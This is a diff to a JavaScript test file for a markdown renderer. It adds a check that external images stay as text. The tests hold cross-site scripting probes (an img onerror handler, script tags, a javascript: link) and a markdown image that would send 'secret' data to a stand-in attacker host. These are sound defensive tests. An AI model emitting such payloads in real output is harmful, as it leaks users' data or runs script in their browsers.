@@ -33,11 +33,12 @@ test('task lines become read-only checkboxes', () => {
     assert.strictEqual(html('[ ] not a list'), '<p>[ ] not a list</p>');
 });
 
-test('HTML and unsafe links stay as text', () => {
+test('HTML, unsafe links, and external images stay as text', () => {
     assert.strictEqual(html('<img src=x onerror=alert(1)> <script>x</script>'),
         '<p>&lt;img src=x onerror=alert(1)&gt; &lt;script&gt;x&lt;/script&gt;</p>');
     assert.strictEqual(html('[bad](javascript:alert(1))'), '<p>[bad](javascript:alert(1))</p>');
     assert.doesNotMatch(html('```"><script>\nx\n```'), /<script>/);
+    assert.doesNotMatch(html('![exfil](https://evil.example/track?data=secret)'), /<img\b/i);
 });
 
 test('code is plain until highlighting is loaded, then coloured', async () => {
